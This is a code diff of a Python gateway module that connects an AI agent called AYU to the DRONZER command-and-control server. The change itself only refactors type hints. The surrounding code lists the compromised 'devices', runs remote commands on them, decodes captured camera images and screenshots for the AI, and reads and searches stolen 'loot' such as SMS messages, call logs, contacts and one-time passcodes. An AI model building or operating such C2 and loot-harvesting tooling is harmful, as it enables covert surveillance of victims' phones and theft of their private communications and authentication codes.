@@ -11,23 +11,26 @@ Acts as the single communication authority between AYU and the DRONZER C2 subsys
 
 from __future__ import annotations
 
-import asyncio
 import base64
-import json
 import logging
-import os
 import sqlite3
 import threading
-from datetime import datetime, timezone
+from datetime import UTC, datetime
 from pathlib import Path
-from typing import Any, Dict, List, Optional, Tuple, Union
+from typing import Any
 
 import httpx
 
 from core.config import (
     DRONZER_API_KEY,
+)
+from core.config import (
     DRONZER_DB_PATH as DEFAULT_DB_PATH,
+)
+from core.config import (
     DRONZER_LOOT_DIR as DEFAULT_LOOT_DIR,
+)
+from core.config import (
     DRONZER_SERVER_URL as DEFAULT_DRONZER_URL,
 )
 
@@ -39,7 +42,7 @@ DESTRUCTIVE_COMMANDS = {"reset", "confirm_reset"}
 class DronzerRouter:
     """Production-grade gateway router for DRONZER client interaction and remote data access."""
 
-    _instance: Optional[DronzerRouter] = None
+    _instance: DronzerRouter | None = None
     _lock = threading.Lock()
 
     def __init__(
@@ -53,7 +56,7 @@ class DronzerRouter:
         self.api_key = api_key or ""
         self.db_path = Path(db_path)
         self.loot_dir = Path(loot_dir)
-        self._http_client: Optional[httpx.AsyncClient] = None
+        self._http_client: httpx.AsyncClient | None = None
 
     @classmethod
     def get_instance(cls) -> DronzerRouter:
@@ -113,7 +116,7 @@ class DronzerRouter:
 
     # ── Fleet & Device Management ─────────────────────────────────────────────
 
-    async def get_devices(self, online_only: bool = False) -> Dict[str, Any]:
+    async def get_devices(self, online_only: bool = False) -> dict[str, Any]:
         """
         Retrieves active devices from remote Dronzer server via Cloudflare Tunnel.
         Falls back to local SQLite query if server is unreachable and DB is local.
@@ -168,11 +171,11 @@ class DronzerRouter:
     async def execute_command(
         self,
         command: str,
-        arg: Optional[str] = None,
-        device_id: Optional[str] = None,
+        arg: str | None = None,
+        device_id: str | None = None,
         timeout: float = 15.0,
         confirmed: bool = False,
-    ) -> Dict[str, Any]:
+    ) -> dict[str, Any]:
         """
         Executes an operational command on a live device via Cloudflare Tunnel.
         Parses output and decodes base64 visual media (c1, c2, ss) for instant AI perception.
@@ -180,7 +183,7 @@ class DronzerRouter:
         clean_cmd = command.lower().strip().removeprefix("!")
         self._validate_safety(clean_cmd, confirmed=confirmed)
 
-        payload: Dict[str, Any] = {
+        payload: dict[str, Any] = {
             "command": clean_cmd,
             "arg": arg,
             "device_id": device_id,
@@ -292,7 +295,7 @@ class DronzerRouter:
 
     # ── Remote Vault & History Queries ────────────────────────────────────────
 
-    async def get_device_logs(self, device_id: str, limit: int = 50) -> List[Dict[str, Any]]:
+    async def get_device_logs(self, device_id: str, limit: int = 50) -> list[dict[str, Any]]:
         """Retrieves command logs from remote server API (with local SQLite fallback)."""
         try:
             client = await self._get_client()
@@ -323,7 +326,7 @@ class DronzerRouter:
                 pass
         return []
 
-    async def get_device_latest_outputs(self, device_id: str) -> Dict[str, Any]:
+    async def get_device_latest_outputs(self, device_id: str) -> dict[str, Any]:
         """Retrieves latest command outputs from remote server API (with local SQLite fallback)."""
         try:
             client = await self._get_client()
@@ -354,7 +357,7 @@ class DronzerRouter:
                 pass
         return {}
 
-    async def get_media_uploads(self, device_id: str, limit: int = 50) -> List[Dict[str, Any]]:
+    async def get_media_uploads(self, device_id: str, limit: int = 50) -> list[dict[str, Any]]:
         """Retrieves media records from remote server API (with local SQLite fallback)."""
         try:
             client = await self._get_client()
@@ -386,7 +389,7 @@ class DronzerRouter:
 
     # ── Remote Loot Queries (Over HTTPS) ──────────────────────────────────────
 
-    async def get_device_loot_inventory(self, device_id: str) -> Dict[str, Any]:
+    async def get_device_loot_inventory(self, device_id: str) -> dict[str, Any]:
         """Retrieves loot file inventory from remote server API (with local folder fallback)."""
         try:
             client = await self._get_client()
@@ -400,8 +403,8 @@ class DronzerRouter:
         if not dev_dir.exists():
             return {"device_id": device_id, "exists": False, "files": [], "categories": {}}
 
-        categories: Dict[str, List[Dict[str, Any]]] = {}
-        all_files: List[Dict[str, Any]] = []
+        categories: dict[str, list[dict[str, Any]]] = {}
+        all_files: list[dict[str, Any]] = []
 
         for p in dev_dir.rglob("*"):
             if p.is_file():
@@ -412,7 +415,7 @@ class DronzerRouter:
                     "category": top_folder,
                     "size_bytes": p.stat().st_size,
                     "is_archive": "archive/" in rel_path,
-                    "modified": datetime.fromtimestamp(p.stat().st_mtime, tz=timezone.utc).isoformat(),
+                    "modified": datetime.fromtimestamp(p.stat().st_mtime, tz=UTC).isoformat(),
                 }
                 all_files.append(file_info)
                 categories.setdefault(top_folder, []).append(file_info)
@@ -425,7 +428,7 @@ class DronzerRouter:
             "files": all_files,
         }
 
-    async def get_commands(self) -> Dict[str, Any]:
+    async def get_commands(self) -> dict[str, Any]:
         """Dynamically fetches the live command catalog from the remote DRONZER server."""
         try:
             client = await self._get_client()
@@ -438,7 +441,7 @@ class DronzerRouter:
 
     async def read_loot_file(
         self, device_id: str, relative_file_path: str, max_chars: int = 20000
-    ) -> Dict[str, Any]:
+    ) -> dict[str, Any]:
         """
         Reads a specific text loot file (e.g. 'messages/sms.txt', 'calls/calllogs.txt').
         Normalizes prefixes like 'loot/{device_id}/' automatically and fetches via HTTPS.
@@ -490,10 +493,10 @@ class DronzerRouter:
     async def search_loot(
         self,
         query: str,
-        device_id: Optional[str] = None,
-        category: Optional[str] = None,
+        device_id: str | None = None,
+        category: str | None = None,
         max_matches: int = 25,
-    ) -> List[Dict[str, Any]]:
+    ) -> list[dict[str, Any]]:
         """
         Searches text loot files for keywords (OTPs, contacts, messages).
         Tries remote server /api/loot/search first, then falls back to inventory search stream.
@@ -518,7 +521,7 @@ class DronzerRouter:
             pass
 
         # 2. Stream fallback: Fetch inventory and grep text files over HTTPS across ALL registered devices
-        matches: List[Dict[str, Any]] = []
+        matches: list[dict[str, Any]] = []
         try:
             if device_id:
                 dev_list = [device_id]
